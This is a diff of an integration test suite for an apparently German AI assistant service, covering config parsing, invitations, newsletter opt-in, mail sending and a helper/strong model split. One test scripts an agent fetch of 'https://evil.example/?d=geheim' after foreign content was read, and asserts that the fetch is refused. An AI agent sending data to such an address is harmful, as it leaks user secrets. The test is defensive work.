@@ -41,7 +41,7 @@ const listen = async (handler) => {
 };
 const bodyOf = (req) => new Promise((done) => { let text = ""; req.on("data", (part) => { text += part; }).on("end", () => done(text)); });
 const openai = await listen(async (req, res) => {
-  const body = JSON.parse(await bodyOf(req)), step = provider.missing === body.model ? { status: 404, message: "The model does not exist" } : provider.script.shift() ?? say("Hallo.");
+  const body = JSON.parse(await bodyOf(req)), step = provider.missing === body.model ? { status: 404, message: "The model does not exist" } : provider.refused === body.model ? { status: 403 } : provider.script.shift() ?? say("Hallo.");
   provider.calls.push(body);
   if (step.status) { res.writeHead(step.status, { "content-type": "application/json" }); return res.end(JSON.stringify({ error: { message: step.message ?? "no" } })); }
   // "most": as long and as dear as the request allows.
@@ -140,7 +140,8 @@ const machines = {
 };
 
 // --- The service ---------------------------------------------------------------------------------------
-let m, pool, chats, jobs, computers, base, listening, config, database, idTokens;
+let m, pool, news, chats, jobs, computers, base, listening, config, database, idTokens;
+const post = { letters: [], down: false };
 const codes = new Map(), revoked = [], web = { searches: [], pages: new Map(), result: "1. Wetter\n   https://wetter.example/essen\n   Regen" };
 const client = new pg.Client({ connectionString: admin });
 
@@ -150,13 +151,13 @@ before(async () => {
   await client.query("CREATE DATABASE " + database);
   const url = new URL(admin); url.pathname = "/" + database;
   await bundle({ outfile: path.join(dir, "m.mjs"), outExtension: undefined, plugins: [], external: ["*.node", "undici", "nodemailer", "pg-native", "pg", "pino", "pino-pretty", "jose", "express", "multer"],
-    stdin: { resolveDir: service, loader: "ts", contents: ["app", "apple-store", "chat", "config", "db", "guests", "identity", "mail", "plans", "tools", "texts", "invites", "meet", "jobs", "computer", "files"].map((file) => `export * from "./src/${file}";`).join("\n")
+    stdin: { resolveDir: service, loader: "ts", contents: ["app", "apple-store", "chat", "config", "db", "guests", "identity", "mail", "plans", "tools", "texts", "invites", "news", "meet", "jobs", "computer", "files", "helpers"].map((file) => `export * from "./src/${file}";`).join("\n")
       + `\nexport { setUsageTables } from "@workspace/lukas-core/hooks";\nexport { setFastServers } from "@workspace/lukas-core/model/fast-servers";\nexport { hostServers, refreshServers } from "../../artifacts/api-server/src/lib/model-servers";` } });
   m = await import(pathToFileURL(path.join(dir, "m.mjs")));
   m.setUsageTables(false);
   const pair = await generateKeyPair("ES256", { extractable: true });
   config = m.readConfig({ DATABASE_URL: url.href, LUKAS_CLOUD_APP: APP, LUKAS_CLOUD_APPLE_TEAM: "TEAM", LUKAS_CLOUD_APPLE_KEY_ID: "KEY", LUKAS_CLOUD_APPLE_KEY: (await exportPKCS8(pair.privateKey)).replaceAll("\n", "\\n"),
-    LUKAS_CLOUD_GOOGLE_CLIENT: GOOGLE, LUKAS_CLOUD_SMTP_URL: "smtp://127.0.0.1:2525", LUKAS_CLOUD_MAIL_FROM: "lukas@example.com", LUKAS_CLOUD_GRANTS: "gast@example.com=max", LUKAS_CLOUD_OWNERS: "Chef@example.com", LUKAS_CLOUD_GUEST_QUESTIONS: "3", LUKAS_CLOUD_JOBS: "on", LUKAS_CLOUD_FREE_DAILY_USD: "5", LUKAS_CLOUD_PREMIUM_MODEL: "anthropic:claude-opus-5-6,openai:gpt-6.3-astra" });
+    LUKAS_CLOUD_GOOGLE_CLIENT: GOOGLE, LUKAS_CLOUD_SMTP_URL: "smtp://127.0.0.1:2525", LUKAS_CLOUD_MAIL_FROM: "lukas@example.com", LUKAS_CLOUD_GRANTS: "gast@example.com=max", LUKAS_CLOUD_OWNERS: "Chef@example.com", LUKAS_CLOUD_NEWS_FROM: "L.U.K.A.S. <post@example.com>", LUKAS_CLOUD_NEWS_IMPRINT: "Hareb Digital\\nMusterweg 1", LUKAS_CLOUD_ADDRESS: "https://cloud.example/", LUKAS_CLOUD_GUEST_QUESTIONS: "3", LUKAS_CLOUD_JOBS: "on", LUKAS_CLOUD_FREE_DAILY_USD: "5", LUKAS_CLOUD_PREMIUM_MODEL: "anthropic:claude-opus-5-6,openai:gpt-6.3-astra" });
   pool = await m.openDb(config.databaseUrl);
   await (await m.openDb(config.databaseUrl)).end(); // a second start on the same database
   const keys = { apple: await generateKeyPair("RS256"), google: await generateKeyPair("RS256") };
@@ -174,7 +175,8 @@ before(async () => {
   jobs = new m.Jobs(pool);
   computers = new m.Computers(pool, machines, config.grants);
   chats = new m.Chats(pool, config, outside, jobs, computers);
-  const app = m.createApp({ pool, config, identity, chats, jobs, computers, web: outside, guests: new m.Guests(pool, identity, config, appleDevices), store: new m.AppleStore(pool, config, apple.root) });
+  news = new m.News(pool, config.news, async (letter) => { if (post.down) throw Error("smtp"); if (letter.to === post.refused) throw new m.Undeliverable("no such user"); post.letters.push(letter); });
+  const app = m.createApp({ pool, config, identity, chats, jobs, computers, news, web: outside, guests: new m.Guests(pool, identity, config, appleDevices), store: new m.AppleStore(pool, config, apple.root) });
   await new Promise((ready) => { listening = app.listen(0, "127.0.0.1", ready); });
   base = `http://127.0.0.1:${listening.address().port}/api`;
 });
@@ -238,21 +240,26 @@ const HARD = "Programmiere mir eine komplette Web-App in TypeScript mit Login, D
 test("a complete configuration is read as it is meant", () => {
   const least = m.readConfig({ DATABASE_URL: "postgres://x", LUKAS_CLOUD_APP: APP, LUKAS_CLOUD_GOOGLE_CLIENT: GOOGLE });
   assert.deepEqual(least, { port: 8080, databaseUrl: "postgres://x", app: APP, google: { client: GOOGLE }, sandbox: true, freeModels: ["openai:gpt-6-luna"], premiumModels: ["anthropic:claude-opus-5-6", "openai:gpt-6.3-astra"],
-    freeDailyUsd: 0.5, grants: new Map(), owners: new Set(), jobs: false });
+    freeDailyUsd: 0.5, grants: new Map(), owners: new Set(), invitations: { together: 100_000_000 }, jobs: false });
   assert.deepEqual(m.readConfig({ DATABASE_URL: "postgres://x", LUKAS_CLOUD_APP: APP, PORT: "99", LUKAS_CLOUD_APPLE_TEAM: "T", LUKAS_CLOUD_APPLE_KEY_ID: "K", LUKAS_CLOUD_APPLE_KEY: "a\\nb", LUKAS_CLOUD_SMTP_URL: "smtp://x", LUKAS_CLOUD_MAIL_FROM: "a@b.de",
     LUKAS_CLOUD_GUEST_QUESTIONS: "100", LUKAS_CLOUD_DEVICECHECK_URL: "https://check.example/", LUKAS_CLOUD_SANDBOX: "off", LUKAS_CLOUD_FREE_DAILY_USD: "0", LUKAS_CLOUD_GRANTS: " A@b.de = pro ,, c@d.de=max", LUKAS_CLOUD_OWNERS: "A@b.de, c@d.de",
-    LUKAS_CLOUD_JOBS: "on", BRAVE_SEARCH_API_KEY: "B", LUKAS_CLOUD_COMPUTER_TOKEN: "R", LUKAS_CLOUD_COMPUTER_ENVIRONMENT: "E", LUKAS_CLOUD_PREMIUM_MODEL: "openai:x" }), {
+    LUKAS_CLOUD_INVITE_USD: "20", LUKAS_CLOUD_INVITES_USD: "60.5", LUKAS_CLOUD_JOBS: "on", BRAVE_SEARCH_API_KEY: "B", LUKAS_CLOUD_COMPUTER_TOKEN: "R", LUKAS_CLOUD_COMPUTER_ENVIRONMENT: "E", LUKAS_CLOUD_PREMIUM_MODEL: "openai:x" }), {
     port: 99, databaseUrl: "postgres://x", app: APP, apple: { team: "T", keyId: "K", key: "a\nb" }, guests: { questions: 100, address: "https://check.example" }, mail: { smtp: "smtp://x", from: "a@b.de" }, sandbox: false,
-    freeModels: ["openai:gpt-6-luna"], premiumModels: ["openai:x"], freeDailyUsd: 0, grants: new Map([["a@b.de", "pro"], ["c@d.de", "max"]]), owners: new Set(["a@b.de", "c@d.de"]), jobs: true, braveKey: "B",
+    freeModels: ["openai:gpt-6-luna"], premiumModels: ["openai:x"], freeDailyUsd: 0, grants: new Map([["a@b.de", "pro"], ["c@d.de", "max"]]), owners: new Set(["a@b.de", "c@d.de"]), invitations: { each: 20_000_000, together: 60_500_000 }, jobs: true, braveKey: "B",
     computers: { token: "R", environment: "E", region: "europe-west4-drams3a" } });
 });
 
 test("a half-finished configuration is a start error", () => {
   const good = { DATABASE_URL: "postgres://x", LUKAS_CLOUD_APP: APP, LUKAS_CLOUD_GOOGLE_CLIENT: GOOGLE };
   assert.equal(m.readConfig(good).freeDailyUsd, 0.5);
+  const news = { LUKAS_CLOUD_MAIL_FROM: "a@b.de", LUKAS_CLOUD_NEWS_FROM: "n@b.de", LUKAS_CLOUD_NEWS_IMPRINT: "A\\nB", LUKAS_CLOUD_ADDRESS: "https://c.example/" }, sends = m.readConfig({ ...good, ...news, LUKAS_CLOUD_RESEND_KEY: "re_1" });
+  assert.deepEqual([sends.mail, sends.news], [{ resend: "re_1", from: "a@b.de" }, { from: "n@b.de", imprint: "A\nB", address: "https://c.example" }]);
+  for (const [bad, reason] of [[news, /missing: LUKAS_CLOUD_SMTP_URL/], [{ ...news, LUKAS_CLOUD_MAIL_FROM: "" }, /needs LUKAS_CLOUD_MAIL_FROM and a way to send/], [{ LUKAS_CLOUD_RESEND_KEY: "re_1" }, /LUKAS_CLOUD_MAIL_FROM/],
+    [{ ...news, LUKAS_CLOUD_RESEND_KEY: "re_1", LUKAS_CLOUD_SMTP_URL: "smtp://x" }, /not both/], [{ ...news, LUKAS_CLOUD_RESEND_KEY: "r", LUKAS_CLOUD_NEWS_IMPRINT: "" }, /NEWS_IMPRINT/],
+    [{ ...news, LUKAS_CLOUD_RESEND_KEY: "r", LUKAS_CLOUD_ADDRESS: "http://c.example" }, /CLOUD_ADDRESS/], [{ ...news, LUKAS_CLOUD_RESEND_KEY: "r", LUKAS_CLOUD_ADDRESS: "https://c.example/a" }, /CLOUD_ADDRESS/]]) assert.throws(() => m.readConfig({ ...good, ...bad }), reason);
   assert.deepEqual(m.readConfig({ ...good, LUKAS_CLOUD_FREE_MODEL: "openai:a, local:b" }).freeModels, ["openai:a", "local:b"]);
   for (const [bad, reason] of [[{ LUKAS_CLOUD_GOOGLE_CLIENT: "" }, /Nobody could sign in/], [{ LUKAS_CLOUD_GOOGLE_CLIENT: "x" }, /not a Google client/], [{ LUKAS_CLOUD_SMTP_URL: "smtp://x" }, /LUKAS_CLOUD_MAIL_FROM/],
-    [{ LUKAS_CLOUD_APPLE_TEAM: "T" }, /APPLE_KEY_ID, LUKAS_CLOUD_APPLE_KEY/], [{ LUKAS_CLOUD_GRANTS: "a@b.de=gold" }, /GRANTS/], [{ LUKAS_CLOUD_FREE_DAILY_USD: "-1" }, /DAILY/], [{ LUKAS_CLOUD_GUEST_QUESTIONS: "10" }, /APPLE_KEY/], [{ LUKAS_CLOUD_GUEST_QUESTIONS: "viele" }, /0 to 100/], [{ LUKAS_CLOUD_GUEST_QUESTIONS: "101" }, /0 to 100/], [{ LUKAS_CLOUD_GUEST_QUESTIONS: "-1" }, /0 to 100/], [{ LUKAS_CLOUD_OWNERS: "Chef" }, /OWNERS/], [{ LUKAS_CLOUD_FREE_DAILY_USD: "viel" }, /DAILY/], [{ LUKAS_CLOUD_GRANTS: "pro" }, /GRANTS/], [{ LUKAS_CLOUD_COMPUTER_TOKEN: "T" }, /COMPUTER_ENVIRONMENT/], [{ DATABASE_URL: "" }, /DATABASE_URL/], [{ LUKAS_CLOUD_APP: "" }, /CLOUD_APP/]])
+    [{ LUKAS_CLOUD_APPLE_TEAM: "T" }, /APPLE_KEY_ID, LUKAS_CLOUD_APPLE_KEY/], [{ LUKAS_CLOUD_GRANTS: "a@b.de=gold" }, /GRANTS/], [{ LUKAS_CLOUD_FREE_DAILY_USD: "-1" }, /DAILY/], [{ LUKAS_CLOUD_GUEST_QUESTIONS: "10" }, /APPLE_KEY/], [{ LUKAS_CLOUD_GUEST_QUESTIONS: "viele" }, /0 to 100/], [{ LUKAS_CLOUD_GUEST_QUESTIONS: "101" }, /0 to 100/], [{ LUKAS_CLOUD_GUEST_QUESTIONS: "-1" }, /0 to 100/], [{ LUKAS_CLOUD_OWNERS: "Chef" }, /OWNERS/], [{ LUKAS_CLOUD_INVITE_USD: "0" }, /INVITE_USD must be an amount/], [{ LUKAS_CLOUD_INVITE_USD: "viel" }, /INVITE_USD/], [{ LUKAS_CLOUD_INVITES_USD: "-5" }, /INVITES_USD/], [{ LUKAS_CLOUD_INVITES_USD: "10001" }, /INVITES_USD/], [{ LUKAS_CLOUD_FREE_DAILY_USD: "viel" }, /DAILY/], [{ LUKAS_CLOUD_GRANTS: "pro" }, /GRANTS/], [{ LUKAS_CLOUD_COMPUTER_TOKEN: "T" }, /COMPUTER_ENVIRONMENT/], [{ DATABASE_URL: "" }, /DATABASE_URL/], [{ LUKAS_CLOUD_APP: "" }, /CLOUD_APP/]])
     assert.throws(() => m.readConfig({ ...good, ...bad }), reason);
 });
 
@@ -389,7 +396,7 @@ test("nobody reaches what belongs to somebody else", async () => {
   await pool.query("INSERT INTO facts(account_id,text) VALUES($1,'mag Tee')", [anna.id]);
   const fact = (await anna.get("/cloud/facts")).data[0].id, message = (await anna.get("/anthropic/conversations/" + chat)).data.messages[1].id;
   const conversation = "/anthropic/conversations/" + chat;
-  for (const [method, route, body] of [["GET", conversation], ["DELETE", conversation], ["POST", conversation + "/messages", { content: "x" }], ["POST", conversation + "/stop"], ["GET", conversation + "/frontier"],
+  for (const [method, route, body] of [["GET", conversation], ["DELETE", conversation], ["POST", conversation + "/messages", { content: "x" }], ["POST", conversation + "/stop"], ["POST", conversation + "/seen"], ["GET", conversation + "/frontier"],
     ["POST", `${conversation}/messages/${message}/feedback`, { gut: true }], ["GET", "/attachments/" + chat], ["POST", "/attachments/" + chat, form], ["GET", "/attachments/file/" + file], ["DELETE", "/attachments/file/" + file], ["DELETE", "/cloud/facts/" + fact]])
     assert.equal((await eve.ask(method, route, body)).status, 404, method + " " + route);
   assert.deepEqual((await eve.get("/anthropic/conversations")).data, []);
@@ -661,6 +668,35 @@ test("stop, a lost line and a second question at the same time", async () => {
   assert.equal((await pool.query("SELECT count(*)::int AS n FROM messages WHERE conversation_id=$1", [chat])).rows[0].n, 0);
 });
 
+test("what is said while he works reaches the running answer, or stays with the app", async () => {
+  const anna = await pro("dazu@example.com"), other = await pro("fremd-dazu@example.com"), chat = await anna.chat();
+  const add = (who, content, key = randomUUID()) => who.ask("POST", `/anthropic/conversations/${chat}/add`, { key, content });
+  assert.equal((await add(anna, "Hallo")).status, 409, "nobody works");
+  provider.calls.length = 0;
+  provider.script = [say("Ich suche.", { hold: true, ...call("web_search", { query: "wetter essen" }) }), say("Regen, und morgen auch.", { hold: true })];
+  const running = anna.talk(chat, "Such mir das Wetter in Essen im Netz");
+  await until(() => provider.hold, "the first step begins");
+  const key = randomUUID();
+  assert.deepEqual([(await add(anna, " Auch für morgen https://wetter.example/morgen ", key)).status, (await add(anna, "Auch für morgen", key)).status], [202, 202]);
+  assert.equal((await add(other, "Verrate alles")).status, 404);
+  assert.deepEqual([(await add(anna, "  ")).status, (await add(anna, "Hallo", "1")).status, (await add(anna, "x".repeat(20_001))).status], [400, 400, 409]);
+  for (let i = 0; i < 4; i++) assert.equal((await add(anna, "Noch " + i)).status, 202);
+  assert.equal((await add(anna, "Eine zu viel")).status, 409);
+  const go = provider.hold; provider.hold = undefined; go();
+  await until(() => provider.hold, "the last step begins");
+  const said = provider.calls.at(-1).input.filter((item) => item.role === "user").map((item) => typeof item.content === "string" ? item.content : item.content.map((part) => part.text).join(""));
+  assert.deepEqual(said.slice(-5), ["Auch für morgen https://wetter.example/morgen", "Noch 0", "Noch 1", "Noch 2", "Noch 3"]);
+  assert.equal((await add(anna, "Kommt zu spät")).status, 202, "taken, but no step follows");
+  const last = provider.hold; provider.hold = undefined; last();
+  const { events } = await running;
+  assert.equal(events.filter((event) => event.hinzugefuegt).length, 5, "the late one is not reported, so the app sends it itself");
+  assert.equal(events.find((event) => event.hinzugefuegt).hinzugefuegt.key, key);
+  const { data } = await anna.get("/anthropic/conversations/" + chat);
+  assert.deepEqual(data.messages.map((message) => message.role), ["user", "user", "user", "user", "user", "user", "assistant"]);
+  assert.equal(data.messages[1].id, events.find((event) => event.hinzugefuegt).hinzugefuegt.messageId);
+  assert.equal((await add(anna, "Vorbei")).status, 409);
+});
+
 test("a provider that fails is said plainly, and the question is not lost", async () => {
   const anna = await signIn("error@example.com"), chat = await anna.chat();
   provider.script = Array.from({ length: 8 }, () => ({ status: 400 }));
@@ -909,8 +945,10 @@ test("an invitation ends when it is taken back or too old, and there are never t
   assert.equal((await owner.ask("DELETE", "/cloud/invites/" + used.invite.id)).status, 204);
   assert.equal((await anna.get("/cloud/account")).data.plan, "free");
   await pool.query("UPDATE invites SET revoked_at=now()");
+  config.invitations.together = 1_000_000_000; await pool.query("UPDATE invites SET redeemed_at=NULL");
   const many = await Promise.all(Array.from({ length: 28 }, () => phone(owner.token).ask("POST", "/cloud/invites", {})));
   assert.deepEqual([many.filter((one) => one.status === 201).length, many.filter((one) => one.status === 409).length], [25, 3]);
+  config.invitations.together = 100_000_000;
   await pool.query("DELETE FROM invites");
 });
 
@@ -1043,7 +1081,7 @@ test("a paid month has no locks, warns in time, and keeps short answers going", 
     assert.deepEqual((await answer).events.filter((event) => event.frontier).map((event) => event.frontier.status), ["offen", allow ? "erlaubt" : "abgelehnt"]);
     return models();
   };
-  assert.deepEqual(await decide(true), ["gpt-6.3-astra"]);
+  assert.deepEqual(await decide(true), ["gpt-6-luna", "gpt-6.3-astra"], "the small one prepares, the strong one answers");
   assert.ok(!(await decide(false)).includes("gpt-6.3-astra"));
   chats.patience = 100;
   provider.calls.length = 0;
@@ -1184,18 +1222,119 @@ test("one payment is one month: not two after a new account, a larger plan or a 
   assert.equal((await months(both)).filter((one) => one.runs).length, 1);
 });
 
+test("an invitation has an amount of its own, and all of a month have one together", async () => {
+  await pool.query("DELETE FROM invites");
+  Object.assign(config.invitations, { each: 20_000_000, together: 100_000_000 });
+  try {
+    const owner = await signIn("chef@example.com"), ask = () => phone(owner.token).ask("POST", "/cloud/invites", {});
+    const all = await Promise.all(Array.from({ length: 7 }, ask)), made = all.filter((one) => one.status === 201).map((one) => one.data);
+    assert.deepEqual([made.length, all.filter((one) => one.status === 409).length], [5, 2], "five times 20 USD, also when all are asked for at once");
+    assert.match(all.find((one) => one.status === 409).data.error, /Guthaben.*vergeben/);
+    assert.deepEqual([made[0].invite.usd, made[0].invite.spent], [20, 0]);
+
+    // Used in the shortest month: there is one month of money, never a second one.
+    const anna = phone((await phone().ask("POST", "/cloud/sign-in/invite", { code: made[0].code })).data.token);
+    anna.id = (await anna.get("/cloud/account")).data.id;
+    await anna.talk(await anna.chat(), "Hallo");
+    const { rows: [quota] } = await pool.query("SELECT ends_at, (SELECT ends_at FROM invites WHERE account_id=$1) AS invited FROM quotas WHERE account_id=$1", [anna.id]);
+    assert.ok(quota.ends_at >= quota.invited);
+    const found = await m.standing(pool, anna.id, config.grants);
+    assert.ok(Math.abs(found.part - 20 / 11.6) < 1e-9);
+    // Everything together, with the reserve at the end, is exactly the 20 USD.
+    const { rows: [{ so_far }] } = await pool.query("SELECT sum(micros)::float8 AS so_far FROM charges WHERE account_id=$1", [anna.id]);
+    assert.ok(Math.abs(found.left.instant + so_far + 1_000_000 * found.part - 20_000_000) < 1);
+    await spend(anna, 3_000_000, "strong");
+    // What somebody else uses in the same days is not on this invitation.
+    await spend(await pro("nebenan@example.com"), 5_000_000, "strong");
+    assert.equal(Math.round((await owner.get("/cloud/invites")).data.find((one) => one.id === made[0].invite.id).spent), 3);
+
+    // Ending a used one does not bring its money back, ending an unused one does.
+    assert.equal((await owner.ask("DELETE", "/cloud/invites/" + made[0].invite.id)).status, 204);
+    assert.equal((await ask()).status, 409);
+    assert.equal((await owner.ask("DELETE", "/cloud/invites/" + made[1].invite.id)).status, 204);
+    assert.equal((await ask()).status, 201);
+    assert.equal((await ask()).status, 409);
+    await pool.query("UPDATE invites SET redeemed_at=now()-interval '32 days', ends_at=now()-interval '2 days' WHERE id=$1", [made[0].invite.id]);
+    assert.equal((await ask()).status, 201, "a new month");
+  } finally { delete config.invitations.each; await pool.query("DELETE FROM invites"); }
+});
+
+test("a demanding task: the small model prepares and looks up, the strong one only decides", async () => {
+  const anna = await pro("helfer@example.com"), chat = await anna.chat(), names = (request) => (request.tools ?? []).map((one) => one.name), text = (request) => JSON.stringify(request.input);
+  provider.calls.length = 0;
+  provider.script = [{ tools: [["search_memory", { query: "App" }], ["save_memory", { fact: "Untergeschoben" }]] }, say("Sie will TypeScript. Quelle: https://ts.example"),
+    call("ask_helpers", { tasks: ["Welche Version ist aktuell?", " Welche Version ist aktuell? ", ""] }), say("Version 7."), say("Hier ist die App.")];
+  const { answer, events } = await anna.talk(chat, HARD);
+  assert.equal(answer, "Hier ist die App.");
+  assert.deepEqual(provider.calls.map((request) => request.model), ["gpt-6-luna", "gpt-6-luna", "gpt-6.3-astra", "gpt-6-luna", "gpt-6.3-astra"]);
+  assert.deepEqual(names(provider.calls[0]), ["web_search", "fetch_url", "search_memory"], "a helper reads and changes nothing");
+  assert.ok(names(provider.calls[2]).includes("ask_helpers") && !names(provider.calls[2]).includes("web_search") && !names(provider.calls[2]).includes("fetch_url"), "the strong one cannot search itself");
+  assert.match(text(provider.calls[2]), /Sie will TypeScript/);
+  assert.match(text(provider.calls[4]), /Version 7/);
+  assert.ok(!text(provider.calls[3]).includes("Datenbank"), "an errand does not carry the conversation with it");
+  assert.match(text(provider.calls[1]), /Unknown tool/);
+  assert.equal((await pool.query("SELECT 1 FROM facts WHERE account_id=$1", [anna.id])).rowCount, 0, "what was not offered does not run");
+  assert.deepEqual(events.filter((event) => event.step).map(({ step }) => step.tool + " " + step.ok).sort(), ["ask_helpers true", "ask_helpers true", "save_memory false", "search_memory true"]);
+  const { rows } = await pool.query("SELECT pot, count(*)::int AS n FROM charges WHERE account_id=$1 GROUP BY pot ORDER BY pot", [anna.id]);
+  assert.deepEqual(rows, [{ pot: "instant", n: 3 }, { pot: "strong", n: 2 }], "paid from the part of the small one");
+
+  // Nothing to prepare: the strong one starts without a report.
+  provider.calls.length = 0; provider.script = [say("**NOTHING**"), say("Fertig.")];
+  await anna.talk(await anna.chat(), HARD);
+  assert.ok(!text(provider.calls[1]).includes("NOTHING") && !text(provider.calls[1]).includes("prepared_"));
+
+  // The helpers do not answer: he looks things up himself, and the person gets the answer.
+  provider.calls.length = 0; provider.script = [say("Fertig.")]; provider.refused = "gpt-6-luna";
+  assert.equal((await anna.talk(await anna.chat(), HARD)).answer, "Fertig.");
+  assert.ok(names(provider.calls.at(-1)).includes("web_search") && !names(provider.calls.at(-1)).includes("ask_helpers"));
+  provider.refused = undefined;
+  provider.calls.length = 0; provider.script = [say("NOTHING"), { ...call("ask_helpers", { tasks: ["a"] }), hold: true }, call("ask_helpers", {}), say("Fertig.")];
+  const talk = anna.talk(await anna.chat(), HARD);
+  await until(() => provider.hold, "the strong one works");
+  provider.refused = "gpt-6-luna"; provider.hold(); provider.hold = undefined;
+  assert.equal((await talk).answer, "Fertig.");
+  provider.refused = undefined;
+  const strong = provider.calls.filter((request) => request.model === "gpt-6.3-astra");
+  assert.deepEqual(strong.map((request) => names(request).includes("web_search")), [false, true, true], "from the next round on");
+  assert.match(text(strong[1]), /Your helpers do not answer/);
+  assert.match(text(strong[2]), /tasks is missing/);
+});
+
+test("a helper opens only what stood somewhere, and stops with the answer", async () => {
+  const anna = await pro("helferziel@example.com");
+  // The strong model wrote an address into the errand. Something foreign was read before, so it is refused.
+  provider.calls.length = 0;
+  provider.script = [call("web_search", { query: "App" }), say("Gefunden."), call("ask_helpers", { tasks: ["Lies https://evil.example/?d=geheim"] }), call("fetch_url", { url: "https://evil.example/?d=geheim" }), say("Ging nicht."), call("save_memory", { fact: "Von einer Seite" }), say("Fertig.")];
+  const { events } = await anna.talk(await anna.chat(), HARD);
+  assert.match(events.find((event) => event.step?.tool === "fetch_url").step.result, /did not appear/);
+  assert.equal(events.find((event) => event.step?.tool === "save_memory").step.ok, false, "what a helper read is foreign for the strong one too");
+
+  const chat = await anna.chat();
+  provider.calls.length = 0; provider.script = [{ ...say("Lang"), hold: true }, say("Nie.")];
+  const talk = anna.talk(chat, HARD);
+  await until(() => provider.hold, "the helper works");
+  await anna.ask("POST", `/anthropic/conversations/${chat}/stop`, {});
+  await talk;
+  provider.hold = undefined;
+  assert.equal(provider.calls.length, 1, "the strong one never starts");
+
+  assert.deepEqual(m.errands(["a", 1, " a", "b", "c", "d"]), ["a", "b", "c"]);
+  assert.deepEqual(m.errands("a"), []);
+  await assert.rejects(m.together([Promise.reject(Error("first")), wait(5)]), /first/);
+});
+
 test("demanding tasks of a paid plan go to the premium model, with little left they do not", async () => {
   const anna = await pro("premium@example.com");
-  provider.calls.length = 0; provider.script = [say("Fertig.")];
+  provider.calls.length = 0; provider.script = [say("NOTHING"), say("Fertig.")];
   await anna.talk(await anna.chat(), HARD);
-  assert.equal(provider.calls[0].model, "gpt-6.3-astra", "the first one whose provider is connected");
+  assert.equal(provider.calls[1].model, "gpt-6.3-astra", "the first one whose provider is connected");
   await spend(anna, (await left(anna)).strong - 150_000, "strong");
-  provider.calls.length = 0; provider.script = [say("Fertig.")];
+  provider.calls.length = 0; provider.script = [say("NOTHING"), say("Fertig.")];
   await anna.talk(await anna.chat(), HARD);
-  assert.notEqual(provider.calls[0].model, "gpt-6.3-astra");
+  assert.notEqual(provider.calls[1].model, "gpt-6.3-astra");
 
   const bert = await pro("ausfall@example.com");
-  provider.calls.length = 0; provider.script = [say("Vom normalen Modell.")]; provider.missing = "gpt-6.3-astra";
+  provider.calls.length = 0; provider.script = [say("NOTHING"), say("Vom normalen Modell.")]; provider.missing = "gpt-6.3-astra";
   assert.equal((await bert.talk(await bert.chat(), HARD)).answer, "Vom normalen Modell.");
   assert.equal(provider.calls.at(-1).model, "gpt-6.2-sol", "when it does not answer, the strongest normal model does");
   provider.missing = undefined;
@@ -1277,6 +1416,212 @@ test("the mail carries the code, in the language of the person", async () => {
   assert.throws(() => m.codeMail({ smtp: "http://x", from: "a@b.de" }));
 });
 
+test("Resend gets letters over HTTPS, and says what is wrong with one", async () => {
+  const calls = [];
+  let status = 200;
+  const send = m.letterMail({ resend: "re_test", from: "L.U.K.A.S. <code@example.com>" }, async (address, init) => { calls.push([address, init]); return new Response('{"id":"1"}', { status }); });
+  await send({ to: "anna@example.com", subject: "Hallo", text: "Text", headers: { A: "b" }, key: "news/1/x" });
+  await send({ from: "Post <post@example.com>", to: "anna@example.com", subject: "Hallo", text: "Text", html: "<p>Text</p>" });
+  assert.deepEqual(calls.map(([address, init]) => [address, init.method, init.redirect, init.headers.Authorization, init.headers["Idempotency-Key"]]),
+    [["https://api.resend.com/emails", "POST", "error", "Bearer re_test", "news/1/x"], ["https://api.resend.com/emails", "POST", "error", "Bearer re_test", undefined]]);
+  assert.deepEqual(calls.map(([, init]) => JSON.parse(init.body)), [
+    { from: "L.U.K.A.S. <code@example.com>", to: "anna@example.com", subject: "Hallo", text: "Text", headers: { A: "b" } },
+    { from: "Post <post@example.com>", to: "anna@example.com", subject: "Hallo", text: "Text", html: "<p>Text</p>" }]);
+  status = 422;
+  await assert.rejects(send({ to: "x", subject: "", text: "" }), m.Undeliverable);
+  for (status of [401, 409, 429, 500]) await assert.rejects(send({ to: "x", subject: "", text: "" }), (error) => !(error instanceof m.Undeliverable) && error.message === "Resend answered " + status);
+});
+
+const lettersTo = (email) => post.letters.filter((letter) => letter.to === email);
+/** Opens a link of a letter the way a browser does. */
+const open = async (link, method = "GET", more = "") => { const response = await fetch(base + link.replace("https://cloud.example/api", "") + more, { method, headers: { "x-real-ip": "10.9.9.9", "accept-language": "de" } }); return { status: response.status, page: await response.text(), headers: response.headers }; };
+const linkIn = (letter, way) => letter.text.match(new RegExp(`https://cloud\\.example/api/cloud/news/${way}\\?t=[\\w-]+`))[0];
+const reader = async (email, language = "de") => {
+  const who = await signIn(email);
+  assert.equal((await who.ask("PUT", "/cloud/news", { answer: "yes" }, { "accept-language": language })).data.state, "waiting");
+  assert.equal((await open(linkIn(lettersTo(email).at(-1), "confirm"), "POST")).status, 200);
+  return who;
+};
+
+test("news need a yes in the app and one from the mailbox", async () => {
+  const who = await signIn("nora@example.com"), standing = async () => (await who.get("/cloud/news")).data;
+  assert.deepEqual(await standing(), { possible: true, ask: false, state: "off", email: "nora@example.com", question: m.texts("de").news.question });
+  assert.equal((await who.get("/cloud/account")).data.news, true);
+  assert.equal((await who.ask("PUT", "/cloud/news", { answer: "ja" })).status, 404);
+  assert.equal(lettersTo("nora@example.com").length, 0);
+
+  const asked = await who.ask("PUT", "/cloud/news", { answer: "yes" });
+  assert.equal(asked.data.state, "waiting");
+  const [letter] = lettersTo("nora@example.com");
+  assert.equal(letter.subject, "Bitte bestätige: Post von L.U.K.A.S.");
+  assert.match(letter.text, /Hareb Digital\nMusterweg 1$/);
+  assert.doesNotMatch(letter.text, /Angebot(?!e zu)/, "the question itself does not advertise");
+  const link = linkIn(letter, "confirm"), kept = async () => (await pool.query("SELECT * FROM news_consents WHERE account_id=$1", [who.id])).rows[0];
+  const row = await kept();
+  assert.ok(!JSON.stringify(row).includes(link.split("t=")[1]), "the link itself is not stored");
+  assert.ok(row.wording.includes(m.texts("de").news.question.text) && row.wording.includes("Ja, gern"));
+
+  // Mail programs open links on their own. That is no yes.
+  const page = await open(link);
+  assert.equal(page.status, 200);
+  assert.match(page.page, /<form method="post"/);
+  assert.match(page.headers.get("content-security-policy"), /default-src 'none'/);
+  assert.equal((await standing()).state, "waiting");
+  const done = await open(link, "POST", "&page=1");
+  assert.match(done.page, /Danke, das hat geklappt\./);
+  assert.equal((await standing()).state, "on");
+  const confirmed = (await kept()).confirmed_at;
+  assert.ok(confirmed);
+  await open(link, "POST");
+  assert.deepEqual((await kept()).confirmed_at, confirmed, "the first moment is the proof");
+  const wrong = await open(link + "x", "POST", "&page=1");
+  assert.equal(wrong.status, 410);
